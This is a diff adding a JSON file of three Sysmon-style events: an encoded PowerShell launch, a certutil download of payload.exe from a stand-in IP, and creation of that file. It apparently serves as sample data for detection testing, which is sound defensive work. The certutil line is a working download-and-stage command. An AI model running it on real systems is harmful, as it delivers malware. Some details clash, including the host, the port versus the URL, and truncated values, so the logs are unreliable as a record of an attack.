@@ -1,0 +1,46 @@
+[
+  {
+    "event_id_sysmon": "1",
+    "event_category": "process_create",
+    "event_time": "2026-12-19T09:02:11Z",
+    "computer": "WS-DEV-001",
+    "process_name": "powershell.exe",
+    "process_path": "C:\\Windows\\SysWOW64\\WindowsPowerShell\\powershell.exe",
+    "command_line": "powershell.exe -enc JAB...",
+    "pid": 4822,
+    "parent_process": "explorer.exe",
+    "user": "jdoe",
+    "hash_sha256": "a3f5c8e9d1b2",
+    "source": "sysmon",
+    "simulated": false,
+    "severity": "high"
+  },
+  {
+    "event_id_sysmon": "3",
+    "event_category": "network_connect",
+    "event_time": "2026-12-19T09:03:05Z",
+    "computer": "WS-DEV-001",
+    "process_name": "certutil.exe",
+    "process_path": "C:\\Windows\\System32\\certutil.exe",
+    "command_line": "certutil.exe -urlcache -f http://198.51.100.23/payload.exe C:\\Users\\Public\\payload.exe",
+    "src_ip": "10.0.1.10",
+    "dst_ip": "198.51.100.23",
+    "dst_port": 443,
+    "protocol": "tcp",
+    "source": "sysmon",
+    "simulated": false,
+    "severity": "high"
+  },
+  {
+    "event_id_sysmon": "11",
+    "event_category": "file_create",
+    "event_time": "2026-12-19T09:04:00Z",
+    "computer": "SRV-WEB-01",
+    "process_name": "powershell.exe",
+    "target_filename": "C:\\Users\\Public\\payload.exe",
+    "creation_utc": "2026-12-19T09:04:00Z",
+    "source": "sysmon",
+    "simulated": false,
+    "severity": "medium"
+  }
+]
